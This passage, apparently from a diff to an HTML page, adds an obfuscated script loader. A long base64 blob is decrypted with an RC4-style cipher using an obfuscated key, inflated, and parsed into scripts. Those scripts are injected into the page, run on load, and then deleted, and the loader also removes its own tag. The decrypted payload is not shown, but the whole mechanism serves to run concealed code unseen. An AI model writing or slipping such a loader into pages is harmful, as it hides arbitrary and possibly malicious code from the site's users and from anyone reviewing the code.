Yu5zww7P51iTb+JCkSz8eab6OD/ONS7ERCRTtMmiixf4guTSmNQv+S2jlAQBAE+TATa9jEe9UOdXCPiLJ3oaOVX7Zlyw/W8YZxr/u/NinyjF5vFsekNdgH6Xl5nJ2kUbZfdl33vOz0uEq1RmpyPkt4Yy3ZbsLTI0Jj3U/VyzWp2/wlzmO6P0+Cw1WYZE0inrxOMmQlBSPxnmzRZdtTtK9vJgX+oDPJyV2fKMNgUsOLj+Vyy+ICYd5rDesOalwQCZWV37QV8/JD5xMOsQG4vzi+WFaxRqrVicaW++z8lQutyE97nCiCSqODQI11WRApRnMBQjH4+6DgXg/6Vbbe/xzvRnxn6GH6u7XuM2bGII8MSQHgvUCa0J23SwCOWP4bBrZKkGVlSa4sN56rg/kw/eWCIoFkU2zw7/pBf3d8bJpgOuDvJf3wQzBjphcMkwjtwn9AOBek5k5maMALaKVZ1zCW91klfnR2geYW4o4l7RzfhNaubDmbFLwcinEu5J5B04+80TGFuieJjmQK61Amt773BhDgvD+aIa0LekdUTjas0oWAgJR50/2ZZjFb63mHCR5By1OyOrKqSZTIZiyntsKq60JALH/n6+EnwQ45df+AQDpPJeIow7iKY95yGasS/sARvKSbifgEv+Tkmla6ZrOZvcvejC9jF0k3BsxisDv9UHTh8IaHqEpSziq1dXkbZw1VyUKZJp8CJct+n8aLmz8s7KOCvVuhN1Jgs5Tx1R3VhCb0b7N0smEZFoH7ddeUCV2SsaItjzepWG3/uetpLCoS2kvjyKtzkqGMIhmPwQyxIKL8IkTKURgFxa+/h1jxYb7jSrADqAmVdzya2fBrG57rCPX/puTl9/U99PhAW4Ebz9cRS7J6i4ttE5ZPwNTHTnYmI/IwMN1IQ7OYvuu3OoXWe+m6/Lh5mkf3NyHsfyUF5ZqJrgPYJN/vYOmJGfw2LgQFx27zwNBK34aDIkTk2xuSchcwO0Ka1YMuNeDcmUqBMQSiS00W9Snw4DOKDj3Uvtmx8pvWUCdkIObMckIVHcB+7APEONe8MTmQV6U7noJciVLcVxrg0l6k3Fpplz6OYZEX0CksHdmwjWXw/sCMBoyJn1EBFTzDMJ+NGpIrE4ELHTj0ZuKYLfg0OR4c4IB4l13zLpES7mvUz449Q");
+  var _n=_p.length,_b=new Uint8Array(_n);
+  for(var _i=0;_i<_n;_i++)_b[_i]=_p.charCodeAt(_i);
+  _p=null;
+  var _k=new TextEncoder().encode(_c+"|"+_d([26, 122, 42, 121, 63, 63, 63, 106, 14, 44, 38, 25, 59, 38, 104, 123, 121, 123, 127, 109, 4, 40, 57, 5, 38, 42, 34]));
+  var _S=new Uint8Array(256),_j=0,_t;
+  for(var _i=0;_i<256;_i++)_S[_i]=_i;
+  for(var _i=0;_i<256;_i++){_j=(_j+_S[_i]+_k[_i%_k.length])&255;_t=_S[_i];_S[_i]=_S[_j];_S[_j]=_t;}
+  var _x=0,_y=0;
+  for(var _i=0;_i<_n;_i++){_x=(_x+1)&255;_y=(_y+_S[_x])&255;_t=_S[_x];_S[_x]=_S[_y];_S[_y]=_t;_b[_i]^=_S[(_S[_x]+_S[_y])&255];}
+  new Response(new Blob([_b]).stream().pipeThrough(new DecompressionStream("deflate-raw"))).text().then(function(_txt){
+    _b=null;
+    var _arr=JSON.parse(_txt);
+    _txt=null;
+    for(var _i=0;_i<_arr.length;_i++){
+      (function(_item){
+        var _sc=document.createElement("script");
+        if(_item[0])_sc.type="module";
+        _sc.textContent=_item[1];
+        document.body.appendChild(_sc);
+        if(!_item[0]){_sc.remove();}
+        else{setTimeout(function(){try{_sc.remove();}catch(_e){}},2500);}
+      })(_arr[_i]);
+    }
+    _arr=null;
+    if(document.readyState!=="loading"){
+      try{document.dispatchEvent(new Event("DOMContentLoaded"));}catch(_e){}
+      try{window.dispatchEvent(new Event("DOMContentLoaded"));}catch(_e){}
+    }
+    if(document.readyState==="complete"&&typeof window.onload==="function"){
+      try{window.onload();}catch(_e){}
+    }
+  }).catch(function(){_kill();});
+  try{if(document.currentScript)document.currentScript.remove();}catch(_e){}
+})();
+</script>
+</body>
+</html>
